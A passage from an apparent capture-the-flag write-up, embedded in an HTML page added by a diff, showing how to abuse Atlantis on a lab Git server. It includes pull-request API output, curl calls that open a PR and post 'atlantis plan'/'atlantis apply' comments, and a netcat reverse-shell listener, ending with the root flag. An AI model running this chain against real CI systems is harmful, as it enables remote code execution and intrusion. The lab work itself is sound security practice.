+      "forks_count": 0,
+      "watchers_count": 3,
+      "open_issues_count": 0,
+      "open_pr_counter": 0,
+      "release_counter": 0,
+      "default_branch": "main",
+      "archived": false,
+      "created_at": "2025-10-29T20:17:45Z",
+      "updated_at": "2026-12-01T05:38:12Z",
+      "archived_at": "1970-01-01T00:00:00Z",
+      "permissions": {
+        "admin": false,
+        "push": false,
+        "pull": true
+      },
+      "has_code": false,
+      "has_issues": true,
+      "internal_tracker": {
+        "enable_time_tracker": true,
+        "allow_only_contributors_to_track_time": true,
+        "enable_issue_dependencies": true
+      },
+      "has_wiki": true,
+      "has_pull_requests": true,
+      "has_projects": true,
+      "projects_mode": "all",
+      "has_releases": true,
+      "has_packages": false,
+      "has_actions": false,
+      "ignore_whitespace_conflicts": false,
+      "allow_merge_commits": true,
+      "allow_rebase": true,
+      "allow_rebase_explicit": true,
+      "allow_squash_merge": true,
+      "allow_fast_forward_only_merge": true,
+      "allow_rebase_update": true,
+      "allow_manual_merge": false,
+      "autodetect_manual_merge": false,
+      "default_delete_branch_after_merge": false,
+      "default_merge_style": "merge",
+      "default_allow_maintainer_edit": false,
+      "avatar_url": "",
+      "internal": false,
+      "mirror_interval": "",
+      "object_format_name": "sha1",
+      "mirror_updated": "0001-01-01T00:00:00Z",
+      "topics": [],
+      "licenses": []
+    }
+  },
+  "head": {
+    "label": "rs",
+    "ref": "rs",
+    "sha": "0000ed15b3824755d2f20bf41addeca938ae85d8",
+    "repo_id": 2,
+    "repo": {
+      "id": 2,
+      "owner": {
+        "id": 2,
+        "login": "gitCorp",
+        "login_name": "",
+        "source_id": 0,
+        "full_name": "",
+        "email": "gitcorp@noreply.gitoops.local",
+        "avatar_url": "https://gitoops.local/avatars/0eac2817a652978ad37197be708e0a2f",
+        "html_url": "https://gitoops.local/gitCorp",
+        "language": "",
+        "is_admin": false,
+        "last_login": "0001-01-01T00:00:00Z",
+        "created": "2025-10-29T20:17:37Z",
+        "restricted": false,
+        "active": false,
+        "prohibit_login": false,
+        "location": "",
+        "website": "",
+        "description": "string",
+        "visibility": "public",
+        "followers_count": 0,
+        "following_count": 0,
+        "starred_repos_count": 0,
+        "username": "gitCorp"
+      },
+      "name": "private",
+      "full_name": "gitCorp/private",
+      "description": "Private repository",
+      "empty": false,
+      "private": true,
+      "fork": false,
+      "template": false,
+      "mirror": false,
+      "size": 29,
+      "language": "",
+      "languages_url": "https://gitoops.local/api/v1/repos/gitCorp/private/languages",
+      "html_url": "https://gitoops.local/gitCorp/private",
+      "url": "https://gitoops.local/api/v1/repos/gitCorp/private",
+      "link": "",
+      "ssh_url": "ssh://gitea@gitoops.local:2222/gitCorp/private.git",
+      "clone_url": "https://gitoops.local/gitCorp/private.git",
+      "original_url": "",
+      "website": "",
+      "stars_count": 0,
+      "forks_count": 0,
+      "watchers_count": 3,
+      "open_issues_count": 0,
+      "open_pr_counter": 0,
+      "release_counter": 0,
+      "default_branch": "main",
+      "archived": false,
+      "created_at": "2025-10-29T20:17:45Z",
+      "updated_at": "2026-12-01T05:38:12Z",
+      "archived_at": "1970-01-01T00:00:00Z",
+      "permissions": {
+        "admin": false,
+        "push": false,
+        "pull": true
+      },
+      "has_code": false,
+      "has_issues": true,
+      "internal_tracker": {
+        "enable_time_tracker": true,
+        "allow_only_contributors_to_track_time": true,
+        "enable_issue_dependencies": true
+      },
+      "has_wiki": true,
+      "has_pull_requests": true,
+      "has_projects": true,
+      "projects_mode": "all",
+      "has_releases": true,
+      "has_packages": false,
+      "has_actions": false,
+      "ignore_whitespace_conflicts": false,
+      "allow_merge_commits": true,
+      "allow_rebase": true,
+      "allow_rebase_explicit": true,
+      "allow_squash_merge": true,
+      "allow_fast_forward_only_merge": true,
+      "allow_rebase_update": true,
+      "allow_manual_merge": false,
+      "autodetect_manual_merge": false,
+      "default_delete_branch_after_merge": false,
+      "default_merge_style": "merge",
+      "default_allow_maintainer_edit": false,
+      "avatar_url": "",
+      "internal": false,
+      "mirror_interval": "",
+      "object_format_name": "sha1",
+      "mirror_updated": "0001-01-01T00:00:00Z",
+      "topics": [],
+      "licenses": []
+    }
+  },
+  "merge_base": "83dcb89cf451486b1ddecea9fb82a35ae6081a49",
+  "due_date": null,
+  "created_at": "2026-12-01T05:38:35Z",
+  "updated_at": "2026-12-01T05:38:36Z",
+  "closed_at": null,
+  "pin_order": 0
+}
+[manthan@manthanbhatt private]$ 
+```
+
+- Job is up
+![](img/11-atlantis-ui-plan-job.png)
+
+##### Create PR
+
+```bash
+curl -k --request POST \
+  --url https://gitoops.local/api/v1/repos/gitCorp/private/pulls \
+  --header 'Authorization: Token [REDACTED]' \
+  --header 'Content-Type: application/json' \
+  --data '{ "base": "main", "head": "rs2", "title": "main.tf" }' | jq
+```
+
+- Prepare listener
+```bash
+nc -lvnp 4444
+```
+- Make new comment to create plan & then apply it
+```bash
+curl -X POST -k https://gitoops.local/api/v1/repos/gitCorp/private/issues/3/comments \
+  -H "Authorization: token [REDACTED]" \
+  -H "Content-Type: application/json" \
+  -d '{"body": "atlantis plan"}'
+```
+
+```bash
+.[manthan@manthanbhatt private]$ curl -X POST -k https://gitoops.local/api/v1/repos/gitCorp/private/issues/3/comments \
+  -H "Authorization: token [REDACTED]" \
+  -H "Content-Type: application/json" \
+  -d '{"body": "atlantis plan"}'
+{"id":32,"html_url":"https://gitoops.local/gitCorp/private/pulls/3#issuecomment-32","pull_request_url":"https://gitoops.local/gitCorp/private/pulls/3","issue_url":"","user":{"id":3,"login":"atlantis","login_name":"","source_id":0,"full_name":"atlantis","email":"atlantis@noreply.gitoops.local","avatar_url":"https://gitoops.local/avatars/6110360c92ad434f7c9a83d192fc10e2","html_url":"https://gitoops.local/atlantis","language":"","is_admin":false,"last_login":"0001-01-01T00:00:00Z","created":"2025-10-29T20:17:46Z","restricted":false,"active":false,"prohibit_login":false,"location":"","website":"","description":"","visibility":"private","followers_count":0,"following_count":0,"starred_repos_count":0,"username":"atlantis"},"original_author":"","original_author_id":0,"body":"atlantis plan","assets":[],"created_at":"2026-12-01T05:41:26Z","updated_at":"2026-12-01T05:41:26Z"}
+[manthan@manthanbhatt private]$ 
+```
+
+
+```bash
+curl -X POST -k https://gitoops.local/api/v1/repos/gitCorp/private/issues/3/comments \
+  -H "Authorization: token [REDACTED]" \
+  -H "Content-Type: application/json" \
+  -d '{"body": "atlantis apply"}'
+```
+
+```bash
+[manthan@manthanbhatt private]$ curl -X POST -k https://gitoops.local/api/v1/repos/gitCorp/private/issues/3/comments \
+  -H "Authorization: token [REDACTED]" \
+  -H "Content-Type: application/json" \
+  -d '{"body": "atlantis apply"}'
+{"id":35,"html_url":"https://gitoops.local/gitCorp/private/pulls/3#issuecomment-35","pull_request_url":"https://gitoops.local/gitCorp/private/pulls/3","issue_url":"","user":{"id":3,"login":"atlantis","login_name":"","source_id":0,"full_name":"atlantis","email":"atlantis@noreply.gitoops.local","avatar_url":"https://gitoops.local/avatars/6110360c92ad434f7c9a83d192fc10e2","html_url":"https://gitoops.local/atlantis","language":"","is_admin":false,"last_login":"0001-01-01T00:00:00Z","created":"2025-10-29T20:17:46Z","restricted":false,"active":false,"prohibit_login":false,"location":"","website":"","description":"","visibility":"private","followers_count":0,"following_count":0,"starred_repos_count":0,"username":"atlantis"},"original_author":"","original_author_id":0,"body":"atlantis apply","assets":[],"created_at":"2026-12-01T05:45:15Z","updated_at":"2026-12-01T05:45:15Z"}
+[manthan@manthanbhatt private]$ 
+```
+
+### Got the root flag
+
+![](img/12-root-flag-redacted.png)
+</script>
+<script src="https://cdn.jsdelivr.net/npm/marked@12.0.2/marked.min.js"></script>
+<script>document.getElementById("out").innerHTML=marked.parse(document.getElementById("md").textContent);</script>
+</body></html>
